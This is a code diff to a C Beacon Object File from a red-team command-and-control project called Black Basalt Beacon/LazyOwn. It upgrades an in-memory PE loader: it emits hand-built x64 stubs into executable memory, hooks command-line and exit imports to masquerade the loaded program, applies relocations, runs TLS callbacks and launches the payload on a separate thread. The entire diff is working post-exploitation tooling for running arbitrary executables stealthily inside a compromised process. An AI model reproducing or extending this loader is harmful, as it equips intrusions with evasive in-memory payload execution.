@@ -1,22 +1,14 @@
 /*
-	This file is part of Black Basalt Beacon.
-
-	Black Basalt Beacon Object file prot is not free software: 
-	you can't redistribute it and/or modify
-	it under the terms of our private License as published by
-	the LazyOwn RedTeam, either version 1 of the License, or
-	(at your option) any later version.
-
-	Black Basalt Beacon BOF LazyLoader is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	License for more details.
-
-	You should have received a copy of the icense
-	along with Black Basalt Beacon BOF LazyLoader.  If not, see <https://lazyown.ct.ws/>.
-
-	Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
-*/
+ * This file is part of Black Basalt Beacon / LazyOwn.
+ * SPDX-License-Identifier: LicenseRef-AGPL-NOAI-1.0
+ *
+ * Copyright (c) LazyOwn RedTeam 2025. All rights reserved.
+ *
+ * Licensed under the AGPLv3 plus the NOAI terms of the
+ * AGPLv3 + NO ANTHROPIC + NO OPENAI + NO GOOGLE + NO XAI
+ * License (AGPL-NOAI-1.0). See the LICENSE file in this
+ * repository for the complete terms.
+ */
 #define WIN32_LEAN_AND_MEAN
 #include <windows.h>
 #include "beacon.h"
@@ -84,6 +76,21 @@ wchar_t* sz_masqCmd_Widh = NULL;
 wchar_t** poi_masqArgvW = NULL;
 char** poi_masqArgvA = NULL;
 int int_masqCmd_Argc = 0;
+
+// Hooks persistentes: el COFFLoader libera las secciones del BOF al volver
+// go(), así que el PE in-memory y su hilo no pueden apuntar al código/.data
+// del COFF. Este bloque sobrevive en memoria VirtualAlloc del proceso.
+static void *g_persist = NULL;
+static void *g_hook_GetCommandLineA = NULL;
+static void *g_hook_GetCommandLineW = NULL;
+static void *g_hook_p_argv = NULL;
+static void *g_hook_p_wargv = NULL;
+static void *g_hook_p_argc = NULL;
+static void *g_hook_getmainargs = NULL;
+static void *g_hook_wgetmainargs = NULL;
+static void *g_hook_exit = NULL;
+static void *g_thread_entry = NULL;
+
 static void ParseArgs(const char* args, int alen, char* host, int* port, char* pe, char* key);
 
 // ================================
@@ -107,6 +114,140 @@ static void* my_memcpy(void* dst, const void* src, size_t len) {
     const char* s = (const char*)src;
     while (len--) *d++ = *s++;
     return dst;
+}
+
+// ---- Tiny x64 code emitters for persistent stubs --------------------
+static unsigned char* emit_mov_rax_imm64(unsigned char* p, unsigned long long v) {
+    *p++ = 0x48; *p++ = 0xB8;
+    my_memcpy(p, &v, 8);
+    return p + 8;
+}
+static unsigned char* emit_ret(unsigned char* p) { *p++ = 0xC3; return p; }
+static unsigned char* emit_mov_rcx_imm64(unsigned char* p, unsigned long long v) {
+    *p++ = 0x48; *p++ = 0xB9;
+    my_memcpy(p, &v, 8);
+    return p + 8;
+}
+static unsigned char* emit_mov_rdx_imm64(unsigned char* p, unsigned long long v) {
+    *p++ = 0x48; *p++ = 0xBA;
+    my_memcpy(p, &v, 8);
+    return p + 8;
+}
+static unsigned char* emit_mov_r8_imm64(unsigned char* p, unsigned long long v) {
+    *p++ = 0x49; *p++ = 0xB8;
+    my_memcpy(p, &v, 8);
+    return p + 8;
+}
+static unsigned char* emit_mov_dword_rcx_imm32(unsigned char* p, unsigned int v) {
+    *p++ = 0xC7; *p++ = 0x01;
+    my_memcpy(p, &v, 4);
+    return p + 4;
+}
+static unsigned char* emit_mov_ptr_rdx_rax(unsigned char* p) {
+    *p++ = 0x48; *p++ = 0x89; *p++ = 0x02;
+    return p;
+}
+static unsigned char* emit_xor_eax_eax(unsigned char* p) {
+    *p++ = 0x31; *p++ = 0xC0;
+    return p;
+}
+static unsigned char* emit_call_rax(unsigned char* p) {
+    *p++ = 0xFF; *p++ = 0xD0;
+    return p;
+}
+
+static unsigned char* persist_page(LPVOID (WINAPI *pVirtualAlloc_fn)(LPVOID, SIZE_T, DWORD, DWORD)) {
+    if (!g_persist)
+        g_persist = pVirtualAlloc_fn(NULL, 0x2000, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    return (unsigned char*)g_persist;
+}
+
+// Allocate persistent copies of the command line + argv values and build
+// position-fixed stubs. Called while the COFF sections are still alive.
+static BOOL build_persistent_hooks(LPVOID (WINAPI *pVirtualAlloc_fn)(LPVOID, SIZE_T, DWORD, DWORD),
+                                   void* exitThread) {
+    unsigned char* base = persist_page(pVirtualAlloc_fn);
+    if (!base) return FALSE;
+
+    char* ansi = (char*)(base + 0x100);
+    if (sz_masqCmd_Ansi) {
+        int i = 0;
+        while (sz_masqCmd_Ansi[i] && i < 0xFF) { ansi[i] = sz_masqCmd_Ansi[i]; i++; }
+        ansi[i] = 0;
+    } else {
+        ansi[0] = 0;
+    }
+
+    // Data slots read by the __p___* hooks
+    *(void**)(base + 0x00) = poi_masqArgvA;
+    *(void**)(base + 0x08) = poi_masqArgvW;
+    *(int*)(base + 0x10) = int_masqCmd_Argc;
+    *(void**)(base + 0x18) = ansi;
+    *(void**)(base + 0x20) = sz_masqCmd_Widh;
+
+    unsigned char* p = base + 0x200;
+
+    g_hook_GetCommandLineA = p;
+    p = emit_mov_rax_imm64(p, (unsigned long long)ansi);
+    p = emit_ret(p);
+
+    g_hook_GetCommandLineW = p;
+    p = emit_mov_rax_imm64(p, (unsigned long long)sz_masqCmd_Widh);
+    p = emit_ret(p);
+
+    g_hook_p_argv = p;
+    p = emit_mov_rax_imm64(p, (unsigned long long)(base + 0x00));
+    p = emit_ret(p);
+
+    g_hook_p_wargv = p;
+    p = emit_mov_rax_imm64(p, (unsigned long long)(base + 0x08));
+    p = emit_ret(p);
+
+    g_hook_p_argc = p;
+    p = emit_mov_rax_imm64(p, (unsigned long long)(base + 0x10));
+    p = emit_ret(p);
+
+    g_hook_getmainargs = p;
+    p = emit_mov_dword_rcx_imm32(p, (unsigned int)int_masqCmd_Argc);
+    p = emit_mov_rax_imm64(p, (unsigned long long)poi_masqArgvA);
+    p = emit_mov_ptr_rdx_rax(p);
+    p = emit_xor_eax_eax(p);
+    p = emit_ret(p);
+
+    g_hook_wgetmainargs = p;
+    p = emit_mov_dword_rcx_imm32(p, (unsigned int)int_masqCmd_Argc);
+    p = emit_mov_rax_imm64(p, (unsigned long long)poi_masqArgvW);
+    p = emit_mov_ptr_rdx_rax(p);
+    p = emit_xor_eax_eax(p);
+    p = emit_ret(p);
+
+    g_hook_exit = p;
+    *p++ = 0x48; *p++ = 0xC7; *p++ = 0xC1; *p++ = 0; *p++ = 0; *p++ = 0; *p++ = 0; // mov rcx, 0
+    p = emit_mov_rax_imm64(p, (unsigned long long)exitThread);
+    *p++ = 0x48; *p++ = 0x83; *p++ = 0xEC; *p++ = 0x28; // sub rsp, 0x28
+    p = emit_call_rax(p);
+    *p++ = 0x48; *p++ = 0x83; *p++ = 0xC4; *p++ = 0x28; // add rsp, 0x28
+    p = emit_ret(p);
+
+    g_thread_entry = NULL;
+    return TRUE;
+}
+
+static void build_thread_trampoline(LPVOID (WINAPI *pVirtualAlloc_fn)(LPVOID, SIZE_T, DWORD, DWORD),
+                                    unsigned long long entryPoint, unsigned long long imageBase) {
+    unsigned char* base = persist_page(pVirtualAlloc_fn);
+    if (!base) return;
+    unsigned char* p = base + 0x800;
+    // Call entryPoint(imageBase, DLL_PROCESS_ATTACH, NULL) then return.
+    p = emit_mov_rcx_imm64(p, imageBase);
+    p = emit_mov_rdx_imm64(p, 1);
+    p = emit_mov_r8_imm64(p, 0);
+    p = emit_mov_rax_imm64(p, entryPoint);
+    *p++ = 0x48; *p++ = 0x83; *p++ = 0xEC; *p++ = 0x28; // sub rsp, 0x28
+    p = emit_call_rax(p);
+    *p++ = 0x48; *p++ = 0x83; *p++ = 0xC4; *p++ = 0x28; // add rsp, 0x28
+    p = emit_ret(p);
+    g_thread_entry = base + 0x800;
 }
 
 
@@ -366,27 +507,27 @@ BOOL RepairIAT(PVOID modulePtr) {
                 FARPROC addr = (FARPROC)pGetProcAddress((HMODULE)pLoadLibraryA(lib_name), func_name);
 
                 if (hijackCmdline && my_stricmp(func_name, "GetCommandLineA") == 0) {
-                    fieldThunk->u1.Function = (ULONG_PTR)hookGetCommandLineA;
+                    fieldThunk->u1.Function = (ULONG_PTR)g_hook_GetCommandLineA;
                 } else if (hijackCmdline && my_stricmp(func_name, "GetCommandLineW") == 0) {
-                    fieldThunk->u1.Function = (ULONG_PTR)hookGetCommandLineW;
+                    fieldThunk->u1.Function = (ULONG_PTR)g_hook_GetCommandLineW;
                 } else if (hijackCmdline && my_stricmp(func_name, "__wgetmainargs") == 0) {
-                    fieldThunk->u1.Function = (ULONG_PTR)hook__wgetmainargs;
+                    fieldThunk->u1.Function = (ULONG_PTR)g_hook_wgetmainargs;
                 } else if (hijackCmdline && my_stricmp(func_name, "__getmainargs") == 0) {
-                    fieldThunk->u1.Function = (ULONG_PTR)hook__getmainargs;
+                    fieldThunk->u1.Function = (ULONG_PTR)g_hook_getmainargs;
                 } else if (hijackCmdline && my_stricmp(func_name, "__p___argv") == 0) {
-                    fieldThunk->u1.Function = (ULONG_PTR)hook__p___argv;
+                    fieldThunk->u1.Function = (ULONG_PTR)g_hook_p_argv;
                 } else if (hijackCmdline && my_stricmp(func_name, "__p___wargv") == 0) {
-                    fieldThunk->u1.Function = (ULONG_PTR)hook__p___wargv;
+                    fieldThunk->u1.Function = (ULONG_PTR)g_hook_p_wargv;
                 } else if (hijackCmdline && my_stricmp(func_name, "__p___argc") == 0) {
-                    fieldThunk->u1.Function = (ULONG_PTR)hook__p___argc;
+                    fieldThunk->u1.Function = (ULONG_PTR)g_hook_p_argc;
                 } else if (hijackCmdline && (
                     my_stricmp(func_name, "exit") == 0 ||
                     my_stricmp(func_name, "_Exit") == 0 ||
                     my_stricmp(func_name, "_exit") == 0 ||
                     my_stricmp(func_name, "quick_exit") == 0)) {
-                    fieldThunk->u1.Function = (ULONG_PTR)hookexit;
+                    fieldThunk->u1.Function = (ULONG_PTR)g_hook_exit;
                 } else if (hijackCmdline && my_stricmp(func_name, "ExitProcess") == 0) {
-                    fieldThunk->u1.Function = (ULONG_PTR)hookExitProcess;
+                    fieldThunk->u1.Function = (ULONG_PTR)g_hook_exit;
                 } else {
                     fieldThunk->u1.Function = (ULONG_PTR)addr;
                 }
@@ -401,28 +542,100 @@ BOOL RepairIAT(PVOID modulePtr) {
     return TRUE;
 }
 
-DWORD WINAPI RunPE(LPVOID lpParameter) {
-    void (*entryPoint)() = (void(*)())lpParameter;
-    entryPoint();
-    return 0;
+static DWORD section_protection(DWORD ch) {
+    BOOL ex = (ch & IMAGE_SCN_MEM_EXECUTE) != 0;
+    BOOL rd = (ch & IMAGE_SCN_MEM_READ) != 0;
+    BOOL wr = (ch & IMAGE_SCN_MEM_WRITE) != 0;
+    if (ex) {
+        if (wr) return PAGE_EXECUTE_READWRITE;
+        if (rd) return PAGE_EXECUTE_READ;
+        return PAGE_EXECUTE;
+    }
+    if (wr) return PAGE_READWRITE;
+    if (rd) return PAGE_READONLY;
+    return PAGE_NOACCESS;
+}
+
+static BOOL ApplyRelocations(BYTE* pImageBase, IMAGE_NT_HEADERS* ntHeader, ULONG_PTR delta) {
+    if (!delta) return TRUE;
+    IMAGE_DATA_DIRECTORY* relocDir = &ntHeader->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC];
+    if (!relocDir->VirtualAddress || !relocDir->Size) return TRUE;
+    DWORD imgSize = ntHeader->OptionalHeader.SizeOfImage;
+    if (relocDir->VirtualAddress > imgSize || relocDir->Size > imgSize - relocDir->VirtualAddress)
+        return FALSE;
+    BYTE* base = pImageBase + relocDir->VirtualAddress;
+    DWORD off = 0;
+    while (off + sizeof(IMAGE_BASE_RELOCATION) <= relocDir->Size) {
+        IMAGE_BASE_RELOCATION* block = (IMAGE_BASE_RELOCATION*)(base + off);
+        if (block->SizeOfBlock < sizeof(IMAGE_BASE_RELOCATION)) break;
+        DWORD entries = (block->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / sizeof(WORD);
+        WORD* item = (WORD*)(block + 1);
+        for (DWORD i = 0; i < entries; i++) {
+            WORD type = item[i] >> 12;
+            WORD rva = item[i] & 0x0FFF;
+            ULONG_PTR target = (ULONG_PTR)block->VirtualAddress + rva;
+            if (type == IMAGE_REL_BASED_DIR64) {
+                if (target + sizeof(ULONG_PTR) > imgSize) continue;
+                ULONG_PTR* ptr = (ULONG_PTR*)(pImageBase + target);
+                *ptr = (ULONG_PTR)((BYTE*)*ptr + delta);
+            } else if (type == IMAGE_REL_BASED_HIGHLOW) {
+                if (target + sizeof(DWORD) > imgSize) continue;
+                DWORD* ptr = (DWORD*)(pImageBase + target);
+                *ptr = (DWORD)(*ptr + (DWORD)delta);
+            }
+        }
+        off += block->SizeOfBlock;
+    }
+    return TRUE;
 }
 
 void PELoader(char* data, DWORD datasize) {
     if (!data || datasize == 0) return;
 
-    masqueradeCmdline();
+    HMODULE (WINAPI *pLoadLibraryA)(LPCSTR) = (HMODULE(WINAPI*)(LPCSTR))__imp_LoadLibraryA;
+    FARPROC (WINAPI *pGetProcAddress)(HMODULE, LPCSTR) = (FARPROC(WINAPI*)(HMODULE, LPCSTR))__imp_GetProcAddress;
+    HMODULE hKernel32 = pLoadLibraryA("kernel32.dll");
+    if (!hKernel32) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] No se pudo cargar kernel32.dll\n");
+        return;
+    }
+
+    typedef LPVOID (WINAPI *pVirtualAlloc)(LPVOID, SIZE_T, DWORD, DWORD);
+    typedef BOOL (WINAPI *pVirtualFree)(LPVOID, SIZE_T, DWORD);
+    typedef BOOL (WINAPI *pVirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
+    typedef HANDLE (WINAPI *pCreateThread)(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
+    typedef BOOL (WINAPI *pCloseHandle)(HANDLE);
+
+    pVirtualAlloc pVirtualAlloc_fn = (pVirtualAlloc)pGetProcAddress(hKernel32, "VirtualAlloc");
+    pVirtualFree pVirtualFree_fn = (pVirtualFree)pGetProcAddress(hKernel32, "VirtualFree");
+    pVirtualProtect pVirtualProtect_fn = (pVirtualProtect)pGetProcAddress(hKernel32, "VirtualProtect");
+    pCreateThread pCreateThread_fn = (pCreateThread)pGetProcAddress(hKernel32, "CreateThread");
+    pCloseHandle pCloseHandle_fn = (pCloseHandle)pGetProcAddress(hKernel32, "CloseHandle");
+
+    if (!pVirtualAlloc_fn || !pVirtualFree_fn || !pVirtualProtect_fn ||
+        !pCreateThread_fn || !pCloseHandle_fn) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] No se pudieron resolver funciones de kernel32\n");
+        return;
+    }
 
     IMAGE_NT_HEADERS* ntHeader = (IMAGE_NT_HEADERS*)GetNTHeaders(data);
     if (!ntHeader) {
         BeaconPrintf(CALLBACK_ERROR, "[-] Invalid PE header\n");
         return;
     }
+    IMAGE_SECTION_HEADER* SectionHeaderArr = (IMAGE_SECTION_HEADER*)((char*)ntHeader + sizeof(DWORD) + sizeof(IMAGE_FILE_HEADER) + ntHeader->FileHeader.SizeOfOptionalHeader);
 
+    // Stubs persistentes (el COFFLoader libera las secciones del BOF al volver go)
+    masqueradeCmdline();
+    void* exitThread = (void*)pGetProcAddress(hKernel32, "ExitThread");
+    if (!build_persistent_hooks(pVirtualAlloc_fn, exitThread)) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] No se pudo reservar pagina persistente\n");
+        return;
+    }
+
+    ULONG_PTR originalImageBase = ntHeader->OptionalHeader.ImageBase;
     IMAGE_DATA_DIRECTORY* relocDir = GetPEDirectory(data, IMAGE_DIRECTORY_ENTRY_BASERELOC);
-    LPVOID preferAddr = (LPVOID)ntHeader->OptionalHeader.ImageBase;
-
-    HMODULE (WINAPI *pLoadLibraryA)(LPCSTR) = (HMODULE(WINAPI*)(LPCSTR))__imp_LoadLibraryA;
-    FARPROC (WINAPI *pGetProcAddress)(HMODULE, LPCSTR) = (FARPROC(WINAPI*)(HMODULE, LPCSTR))__imp_GetProcAddress;
+    LPVOID preferAddr = (LPVOID)originalImageBase;
 
     HMODULE hNtdll = pLoadLibraryA("ntdll.dll");
     if (hNtdll) {
@@ -433,39 +646,27 @@ void PELoader(char* data, DWORD datasize) {
         }
     }
 
-    HMODULE hKernel32 = pLoadLibraryA("kernel32.dll");
-    typedef LPVOID (WINAPI *pVirtualAlloc)(LPVOID, SIZE_T, DWORD, DWORD);
-    typedef BOOL (WINAPI *pVirtualFree)(LPVOID, SIZE_T, DWORD);
-    typedef HANDLE (WINAPI *pCreateThread)(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
-    typedef DWORD (WINAPI *pWaitForSingleObject)(HANDLE, DWORD);
-    typedef BOOL (WINAPI *pCloseHandle)(HANDLE);
-
-    pVirtualAlloc pVirtualAlloc_fn = (pVirtualAlloc)pGetProcAddress(hKernel32, "VirtualAlloc");
-    pVirtualFree pVirtualFree_fn = (pVirtualFree)pGetProcAddress(hKernel32, "VirtualFree");
-    pCreateThread pCreateThread_fn = (pCreateThread)pGetProcAddress(hKernel32, "CreateThread");
-    pWaitForSingleObject pWaitForSingleObject_fn = (pWaitForSingleObject)pGetProcAddress(hKernel32, "WaitForSingleObject");
-    pCloseHandle pCloseHandle_fn = (pCloseHandle)pGetProcAddress(hKernel32, "CloseHandle");
-
-    if (!pVirtualAlloc_fn || !pVirtualFree_fn || !pCreateThread_fn || !pWaitForSingleObject_fn || !pCloseHandle_fn) {
-        BeaconPrintf(CALLBACK_ERROR, "[-] No se pudieron resolver funciones de kernel32\n");
-        return;
-    }
-
-    BYTE* pImageBase = (BYTE*)pVirtualAlloc_fn(preferAddr, ntHeader->OptionalHeader.SizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    BYTE* pImageBase = (BYTE*)pVirtualAlloc_fn(preferAddr, ntHeader->OptionalHeader.SizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     if (!pImageBase && relocDir) {
-        pImageBase = (BYTE*)pVirtualAlloc_fn(NULL, ntHeader->OptionalHeader.SizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        pImageBase = (BYTE*)pVirtualAlloc_fn(NULL, ntHeader->OptionalHeader.SizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     }
     if (!pImageBase) {
         BeaconPrintf(CALLBACK_ERROR, "[-] VirtualAlloc failed\n");
+        return;
+    }
+    if ((LPVOID)pImageBase != preferAddr && !relocDir) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] ImageBase occupied and no .reloc directory\n");
+        pVirtualFree_fn(pImageBase, 0, MEM_RELEASE);
         return;
     }
 
     ntHeader->OptionalHeader.ImageBase = (ULONG_PTR)pImageBase;
     my_memcpy(pImageBase, data, ntHeader->OptionalHeader.SizeOfHeaders);
 
-    IMAGE_SECTION_HEADER* SectionHeaderArr = (IMAGE_SECTION_HEADER*)((char*)ntHeader + sizeof(DWORD) + sizeof(IMAGE_FILE_HEADER) + ntHeader->FileHeader.SizeOfOptionalHeader);
     for (int i = 0; i < ntHeader->FileHeader.NumberOfSections; i++) {
-        if (SectionHeaderArr[i].PointerToRawData + SectionHeaderArr[i].SizeOfRawData > datasize) {
+        if (SectionHeaderArr[i].SizeOfRawData == 0) continue;
+        unsigned long long raw_end = (unsigned long long)SectionHeaderArr[i].PointerToRawData + SectionHeaderArr[i].SizeOfRawData;
+        if (raw_end > datasize) {
             BeaconPrintf(CALLBACK_ERROR, "[-] Section %d exceeds file bounds\n", i);
             pVirtualFree_fn(pImageBase, 0, MEM_RELEASE);
             return;
@@ -473,6 +674,13 @@ void PELoader(char* data, DWORD datasize) {
         my_memcpy(pImageBase + SectionHeaderArr[i].VirtualAddress,
                data + SectionHeaderArr[i].PointerToRawData,
                SectionHeaderArr[i].SizeOfRawData);
+    }
+
+    ULONG_PTR delta = (ULONG_PTR)pImageBase - originalImageBase;
+    if (!ApplyRelocations(pImageBase, ntHeader, delta)) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] Failed to apply relocations\n");
+        pVirtualFree_fn(pImageBase, 0, MEM_RELEASE);
+        return;
     }
 
     if (!RepairIAT(pImageBase)) {
@@ -487,18 +695,63 @@ void PELoader(char* data, DWORD datasize) {
         pVirtualFree_fn(pImageBase, 0, MEM_RELEASE);
         return;
     }
-
     ULONG_PTR entryPoint = (ULONG_PTR)pImageBase + entryRVA;
-    BeaconPrintf(CALLBACK_OUTPUT, "[+] Starting PE at %p...\n", (void*)entryPoint);
 
-    HANDLE hThread = pCreateThread_fn(NULL, 0, RunPE, (LPVOID)entryPoint, 0, NULL);
+    // Protecciones por seccion (ya no RWX global)
+    DWORD imgSize = ntHeader->OptionalHeader.SizeOfImage;
+    for (int i = 0; i < ntHeader->FileHeader.NumberOfSections; i++) {
+        DWORD vsize = SectionHeaderArr[i].Misc.VirtualSize;
+        if (vsize == 0) vsize = SectionHeaderArr[i].SizeOfRawData;
+        if (vsize == 0 || SectionHeaderArr[i].VirtualAddress >= imgSize) continue;
+        if (vsize > imgSize - SectionHeaderArr[i].VirtualAddress)
+            vsize = imgSize - SectionHeaderArr[i].VirtualAddress;
+        DWORD oldProt = 0;
+        DWORD prot = section_protection(SectionHeaderArr[i].Characteristics);
+        pVirtualProtect_fn(pImageBase + SectionHeaderArr[i].VirtualAddress, vsize, prot, &oldProt);
+    }
+    if (ntHeader->OptionalHeader.SizeOfHeaders) {
+        DWORD oldProt = 0;
+        pVirtualProtect_fn(pImageBase, ntHeader->OptionalHeader.SizeOfHeaders, PAGE_READONLY, &oldProt);
+    }
+
+    // Registrar .pdata en la tabla de funciones de unwind
+    IMAGE_DATA_DIRECTORY* excDir = GetPEDirectory(data, IMAGE_DIRECTORY_ENTRY_EXCEPTION);
+    if (excDir && excDir->VirtualAddress && excDir->Size >= sizeof(IMAGE_RUNTIME_FUNCTION_ENTRY)) {
+        typedef BOOLEAN (WINAPI *pRtlAddFunctionTable_t)(PVOID, DWORD, DWORD_PTR);
+        pRtlAddFunctionTable_t pAddTable = (pRtlAddFunctionTable_t)pGetProcAddress(hKernel32, "RtlAddFunctionTable");
+        if (!pAddTable && hNtdll)
+            pAddTable = (pRtlAddFunctionTable_t)pGetProcAddress(hNtdll, "RtlAddFunctionTable");
+        if (pAddTable) {
+            DWORD count = excDir->Size / (DWORD)sizeof(IMAGE_RUNTIME_FUNCTION_ENTRY);
+            pAddTable((PVOID)(pImageBase + excDir->VirtualAddress), count, (DWORD_PTR)pImageBase);
+        }
+    }
+
+    // TLS callbacks antes del entry point
+    IMAGE_DATA_DIRECTORY* tlsDir = GetPEDirectory(data, IMAGE_DIRECTORY_ENTRY_TLS);
+    if (tlsDir && tlsDir->VirtualAddress && tlsDir->Size >= sizeof(IMAGE_TLS_DIRECTORY64)) {
+        IMAGE_TLS_DIRECTORY64* tls = (IMAGE_TLS_DIRECTORY64*)(pImageBase + tlsDir->VirtualAddress);
+        unsigned long long cbAddr = tls->AddressOfCallBacks;
+        if (cbAddr) {
+            void (**cbs)(PVOID, DWORD, PVOID) = (void (**)(PVOID, DWORD, PVOID))(ULONG_PTR)cbAddr;
+            for (int i = 0; cbs[i] && i < 64; i++)
+                cbs[i]((PVOID)pImageBase, DLL_PROCESS_ATTACH, NULL);
+        }
+    }
+
+    build_thread_trampoline(pVirtualAlloc_fn, (unsigned long long)entryPoint, (unsigned long long)pImageBase);
+    if (!g_thread_entry) {
+        BeaconPrintf(CALLBACK_ERROR, "[-] No se pudo construir el trampolin del hilo\n");
+        return;
+    }
+
+    BeaconPrintf(CALLBACK_OUTPUT, "[+] Starting PE at %p (async)...\n", (void*)entryPoint);
+    HANDLE hThread = pCreateThread_fn(NULL, 0, (LPTHREAD_START_ROUTINE)g_thread_entry, NULL, 0, NULL);
     if (hThread) {
-        pWaitForSingleObject_fn(hThread, INFINITE);
         pCloseHandle_fn(hThread);
     } else {
-        BeaconPrintf(CALLBACK_ERROR, "[-] CreateThread failed\n");
-        void (*ep)() = (void(*)())entryPoint;
-        ep();
+        BeaconPrintf(CALLBACK_ERROR, "[-] CreateThread failed, running inline\n");
+        ((void (*)(PVOID, DWORD, PVOID))entryPoint)((PVOID)pImageBase, DLL_PROCESS_ATTACH, NULL);
     }
 }
 
